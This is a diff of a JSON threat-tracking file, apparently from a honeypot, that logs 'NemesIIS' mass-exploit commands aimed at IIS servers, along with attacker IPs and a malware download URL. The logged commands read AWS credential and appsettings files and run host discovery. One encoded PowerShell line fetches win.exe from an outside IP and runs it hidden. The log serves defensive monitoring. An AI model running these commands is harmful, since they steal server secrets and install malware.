-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\gzs 2\u003e %TEMP%\\gzse \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -8518,6 +8833,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -8626,6 +8950,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -8654,6 +8987,15 @@
     },
     {
       "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -8761,6 +9103,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(for /r C:\\inetpub %f in (appsettings*.json) do @type \"%f\") \u003e %TEMP%\\znd 2\u003e %TEMP%\\znde \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -8785,6 +9145,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwB0AG8AcAAnAAoAaQBmACgALQBuAG8AdAAgACQAZQBuAHYAOgBUAEUATQBQACkAewAkAGUAbgB2ADoAVABFAE0AUAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAJwB9AAoAJABwAD0AWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoARQB4AHAAYQBuAGQARQBuAHYAaQByAG8AbgBtAGUAbgB0AFYAYQByAGkAYQBiAGwAZQBzACgAJwAlAFQARQBNAFAAJQBcAHcALgBlAHgAZQAnACkACgAkAHUAPQAnAGgAdAB0AHAAOgAvAC8AMQA2ADAALgAxADEAOQAuADcAMQAuADEAMgA3AC8AYgBpAG4AcwAvAHcAaQBuAC4AZQB4AGUAJwAKAHQAcgB5AHsACgAgACAAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAAKACAAIAAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACQAdQAsACQAcAApAAoAIAAgACQAbgA9ACgARwBlAHQALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAkAHAAKQAuAEwAZQBuAGcAdABoAAoAIAAgAGkAZgAoACQAbgAgAC0AbAB0ACAAMQAwADAAMAAwADAAKQB7AHQAaAByAG8AdwAgACgAJwBzAGkAegBlACAAJwArACQAbgApAH0ACgAgACAAdAByAHkAewBVAG4AYgBsAG8AYwBrAC0ARgBpAGwAZQAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJABwACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAH0AYwBhAHQAYwBoAHsAfQAKACAAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAALQBGAGkAbABlAFAAYQB0AGgAIAAkAHAAIAAtAFcAaQBuAGQAbwB3AFMAdAB5AGwAZQAgAEgAaQBkAGQAZQBuAAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ATwBLACAAJwArACQAbgArACcAIAAnACsAJABwACkACgB9AGMAYQB0AGMAaAB7AAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ARgBBAEkATAAgACcAKwAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAKQAKAH0A) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -8893,6 +9262,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -9274,15 +9652,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -9436,6 +9805,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -9553,6 +9931,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -9581,6 +9968,15 @@
     },
     {
       "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -9697,6 +10093,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "other",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %APP_POOL_CONFIG%) \u003e %TEMP%\\znd 2\u003e %TEMP%\\znde \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -9802,6 +10216,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -10183,15 +10606,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -10345,6 +10759,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -10471,6 +10894,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -10499,6 +10931,15 @@
     },
     {
       "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -10615,6 +11056,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %SystemRoot%\\System32\\config\\systemprofile\\.aws\\credentials) \u003e %TEMP%\\znd 2\u003e %TEMP%\\znde \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -10720,6 +11179,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -11101,15 +11569,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "credential access",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -11263,6 +11722,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -11389,6 +11857,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -11417,6 +11894,15 @@
     },
     {
       "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -11533,6 +12019,24 @@
       "answered_by": "canned"
     },
     {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "credential access",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(type %USERPROFILE%\\.aws\\credentials) \u003e %TEMP%\\znd 2\u003e %TEMP%\\znde \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "credential access",
       "times_seen": 2,
@@ -11638,6 +12142,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\2vi 2\u003e %TEMP%\\2vie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -12019,15 +12532,6 @@
       "answered_by": "canned"
     },
     {
-      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\g8e 2\u003e %TEMP%\\g8ee \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "discovery",
-      "times_seen": 2,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-16",
-      "last_seen": "2026-12-16",
-      "answered_by": "canned"
-    },
-    {
       "command": "(whoami \u0026 hostname) \u003e %TEMP%\\go1 2\u003e %TEMP%\\go1e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "discovery",
       "times_seen": 2,
@@ -12181,6 +12685,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\ogu 2\u003e %TEMP%\\ogue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(whoami \u0026 hostname) \u003e %TEMP%\\ox7 2\u003e %TEMP%\\ox7e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "discovery",
       "times_seen": 2,
@@ -12307,6 +12820,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\t22 2\u003e %TEMP%\\t22e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
       "command": "(whoami \u0026 hostname) \u003e %TEMP%\\tii 2\u003e %TEMP%\\tiie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "discovery",
       "times_seen": 2,
@@ -12335,6 +12857,15 @@
     },
     {
       "command": "(whoami \u0026 hostname) \u003e %TEMP%\\u5i 2\u003e %TEMP%\\u5ie \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\uiu 2\u003e %TEMP%\\uiue \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "discovery",
       "times_seen": 2,
       "distinct_sources": 1,
@@ -12448,6 +12979,24 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\yu6 2\u003e %TEMP%\\yu6e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(whoami \u0026 hostname) \u003e %TEMP%\\zez 2\u003e %TEMP%\\zeze \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -12790,15 +13339,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-14",
       "last_seen": "2026-12-14",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand JABFAHIAcgBvAHIAQQBjAHQAaQBvAG4AUAByAGUAZgBlAHIAZQBuAGMAZQA9ACcAUwB0AG8AcAAnAAoAaQBmACgALQBuAG8AdAAgACQAZQBuAHYAOgBUAEUATQBQACkAewAkAGUAbgB2ADoAVABFAE0AUAA9ACcAQwA6AFwAVwBpAG4AZABvAHcAcwBcAFQAZQBtAHAAJwB9AAoAJABwAD0AWwBFAG4AdgBpAHIAbwBuAG0AZQBuAHQAXQA6ADoARQB4AHAAYQBuAGQARQBuAHYAaQByAG8AbgBtAGUAbgB0AFYAYQByAGkAYQBiAGwAZQBzACgAJwAlAFQARQBNAFAAJQBcAHcALgBlAHgAZQAnACkACgAkAHUAPQAnAGgAdAB0AHAAOgAvAC8AMQA2ADAALgAxADEAOQAuADcAMQAuADEAMgA3AC8AYgBpAG4AcwAvAHcAaQBuAC4AZQB4AGUAJwAKAHQAcgB5AHsACgAgACAAJAB3AD0ATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAAKACAAIAAkAHcALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACQAdQAsACQAcAApAAoAIAAgACQAbgA9ACgARwBlAHQALQBJAHQAZQBtACAALQBMAGkAdABlAHIAYQBsAFAAYQB0AGgAIAAkAHAAKQAuAEwAZQBuAGcAdABoAAoAIAAgAGkAZgAoACQAbgAgAC0AbAB0ACAAMQAwADAAMAAwADAAKQB7AHQAaAByAG8AdwAgACgAJwBzAGkAegBlACAAJwArACQAbgApAH0ACgAgACAAdAByAHkAewBVAG4AYgBsAG8AYwBrAC0ARgBpAGwAZQAgAC0ATABpAHQAZQByAGEAbABQAGEAdABoACAAJABwACAALQBFAHIAcgBvAHIAQQBjAHQAaQBvAG4AIABTAGkAbABlAG4AdABsAHkAQwBvAG4AdABpAG4AdQBlAH0AYwBhAHQAYwBoAHsAfQAKACAAIABTAHQAYQByAHQALQBQAHIAbwBjAGUAcwBzACAALQBGAGkAbABlAFAAYQB0AGgAIAAkAHAAIAAtAFcAaQBuAGQAbwB3AFMAdAB5AGwAZQAgAEgAaQBkAGQAZQBuAAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ATwBLACAAJwArACQAbgArACcAIAAnACsAJABwACkACgB9AGMAYQB0AGMAaAB7AAoAIAAgAFcAcgBpAHQAZQAtAE8AdQB0AHAAdQB0ACAAKAAnAE4ARQBNAEUAUwBJAEkAUwAtAEIATwBUAC0ARgBBAEkATAAgACcAKwAkAF8ALgBFAHgAYwBlAHAAdABpAG8AbgAuAE0AZQBzAHMAYQBnAGUAKQAKAH0A) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-17",
-      "last_seen": "2026-12-17",
       "answered_by": "canned"
     },
     {
@@ -14718,6 +15258,14 @@
       "source": "observed"
     },
     {
+      "ip": "185.211.100.226",
+      "first_seen": "2026-12-17",
+      "last_seen": "2026-12-17",
+      "requests": 20,
+      "kind": "exploit",
+      "source": "observed"
+    },
+    {
       "ip": "185.220.101.39",
       "first_seen": "2026-12-16",
       "last_seen": "2026-12-16",
@@ -15707,7 +16255,7 @@
       "ip": "46.19.138.203",
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-17",
-      "requests": 13951,
+      "requests": 14405,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
@@ -16207,7 +16755,7 @@
       "ip": "91.92.47.16",
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-17",
-      "requests": 294,
+      "requests": 588,
       "kind": "exploit",
       "user_agents": [
         "NemesIIS-mass-exploit/1.0.0",
@@ -17004,7 +17552,7 @@
       "size": 4789760,
       "url": "http://160.119.71.127/bins/win.exe",
       "virustotal": "7/68",
-      "sandbox_report": "https://tria.ge/261216-w112ksbz9k",
+      "sandbox_report": "https://tria.ge/261217-pmc92ax17j",
       "delivered_by": "NemesIIS"
     },
     {
